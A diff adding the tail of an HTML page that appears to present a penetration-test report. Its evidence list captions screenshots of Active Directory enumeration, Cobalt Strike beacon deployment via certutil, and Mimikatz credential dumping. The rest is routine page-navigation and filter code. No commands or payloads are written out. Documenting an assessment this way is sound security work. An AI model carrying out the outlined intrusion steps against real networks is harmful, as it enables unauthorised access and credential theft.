+    { id: 'E-23', fig: 'Figure 25', title: 'Windows System Directory', desc: 'Enumeration of C:\Windows directory revealing system components and installed software.', src: 'images/E-23.png' },
+    { id: 'E-24', fig: 'Figure 19', title: 'AD User Enumeration (Part 1)', desc: 'PowerShell script execution and initial user list output from Get-ADUser.', src: 'images/E-24.png' },
+    { id: 'E-25', fig: 'Figure 20', title: 'AD User Enumeration (Part 2)', desc: 'Extended user list showing enterprise accounts with Chinese naming conventions.', src: 'images/E-25.png' },
+    { id: 'E-26', fig: 'Figure 21', title: 'AD Group Enumeration', desc: 'Complete listing of Active Directory groups including Domain Admins, Enterprise Admins, Schema Admins.', src: 'images/E-26.png' },
+    { id: 'E-27', fig: 'Figure 22', title: 'AD Computer Enumeration', desc: 'Get-ADComputer output showing 30+ domain-joined systems across the enterprise.', src: 'images/E-27.png' },
+    { id: 'E-28', fig: 'Figure 23', title: 'AD Reports Export', desc: 'CSV export files: ActiveComputers.csv, Computers.csv, DomainInfo.csv, Groups.csv, Users.csv.', src: 'images/E-28.png' },
+    { id: 'E-29', fig: 'Figure 26', title: 'Cobalt Strike Payload Generator', desc: 'Windows Executable (Stageless) configuration for VM Horizon listener.', src: 'images/E-29.png' },
+    { id: 'E-30', fig: 'Figure 27', title: 'Beacon Deployment & Execution', desc: 'certutil download, registry modification, and beacon execution commands.', src: 'images/E-30.png' },
+    { id: 'E-31', fig: 'Figure 28', title: 'Cobalt Strike Process List', desc: 'Beacon process running as SYSTEM alongside other system processes.', src: 'images/E-31.png' },
+    { id: 'E-32', fig: 'Figure 29', title: 'Detailed Process Enumeration', desc: 'Comprehensive process listing showing beacon PID 4320 and system services.', src: 'images/E-32.png' },
+    { id: 'E-33', fig: 'Figure 30', title: 'Credential Dumping Evidence', desc: 'hashdump and Mimikatz logonpasswords execution showing NTLM hash extraction for all accounts.', src: 'images/E-33.png' }
+];
+
+let currentLightboxIndex = 0;
+
+function openLightbox(index) {
+    currentLightboxIndex = index;
+    const data = evidenceData[index];
+    document.getElementById('lightbox-img').src = data.src;
+    document.getElementById('lightbox-info').innerHTML = `
+        <strong style="color: var(--accent-cyan); font-family: var(--font-mono);">${data.id} — ${data.fig}</strong><br>
+        <strong style="color: var(--text-primary);">${data.title}</strong><br>
+        <span style="color: var(--text-secondary); font-size: 0.85rem;">${data.desc}</span>
+    `;
+    document.getElementById('lightbox').classList.add('active');
+    document.body.style.overflow = 'hidden';
+}
+
+function closeLightbox(e) {
+    if (e.target.id === 'lightbox' || e.target.classList.contains('lightbox-close')) {
+        document.getElementById('lightbox').classList.remove('active');
+        document.body.style.overflow = '';
+    }
+}
+
+function navigateLightbox(direction) {
+    currentLightboxIndex += direction;
+    if (currentLightboxIndex < 0) currentLightboxIndex = evidenceData.length - 1;
+    if (currentLightboxIndex >= evidenceData.length) currentLightboxIndex = 0;
+    openLightbox(currentLightboxIndex);
+}
+
+document.addEventListener('keydown', (e) => {
+    if (!document.getElementById('lightbox').classList.contains('active')) return;
+    if (e.key === 'Escape') closeLightbox({target: {id: 'lightbox'}});
+    if (e.key === 'ArrowLeft') navigateLightbox(-1);
+    if (e.key === 'ArrowRight') navigateLightbox(1);
+});
+
+// ===== NAVIGATION =====
+const sections = document.querySelectorAll('section[id]');
+const navLinks = document.querySelectorAll('.nav-link');
+
+function highlightNav() {
+    let current = '';
+    sections.forEach(section => {
+        const sectionTop = section.offsetTop;
+        if (scrollY >= sectionTop - 200) {
+            current = section.getAttribute('id');
+        }
+    });
+    navLinks.forEach(link => {
+        link.classList.remove('active');
+        if (link.getAttribute('href') === '#' + current) {
+            link.classList.add('active');
+        }
+    });
+}
+
+window.addEventListener('scroll', highlightNav);
+highlightNav();
+
+// ===== BACK TO TOP =====
+const backToTop = document.getElementById('backToTop');
+window.addEventListener('scroll', () => {
+    if (window.scrollY > 500) {
+        backToTop.classList.add('visible');
+    } else {
+        backToTop.classList.remove('visible');
+    }
+});
+
+function scrollToTop() {
+    window.scrollTo({ top: 0, behavior: 'smooth' });
+}
+
+// ===== MOBILE SIDEBAR =====
+function toggleSidebar() {
+    document.getElementById('sidebar').classList.toggle('open');
+}
+
+// Close sidebar when clicking a link on mobile
+navLinks.forEach(link => {
+    link.addEventListener('click', () => {
+        if (window.innerWidth <= 1024) {
+            document.getElementById('sidebar').classList.remove('open');
+        }
+    });
+});
+
+// ===== VULNERABILITY FILTERS =====
+function filterVulns(severity) {
+    const cards = document.querySelectorAll('.vuln-card');
+    const buttons = document.querySelectorAll('.filter-btn');
+
+    buttons.forEach(btn => btn.classList.remove('active'));
+    event.target.classList.add('active');
+
+    cards.forEach(card => {
+        if (severity === 'all' || card.dataset.severity === severity) {
+            card.style.display = 'block';
+        } else {
+            card.style.display = 'none';
+        }
+    });
+}
+
+function searchVulns() {
+    const query = document.getElementById('vulnSearch').value.toLowerCase();
+    const cards = document.querySelectorAll('.vuln-card');
+    cards.forEach(card => {
+        const text = card.textContent.toLowerCase();
+        card.style.display = text.includes(query) ? 'block' : 'none';
+    });
+}
+</script>
+
+</body>
+</html>
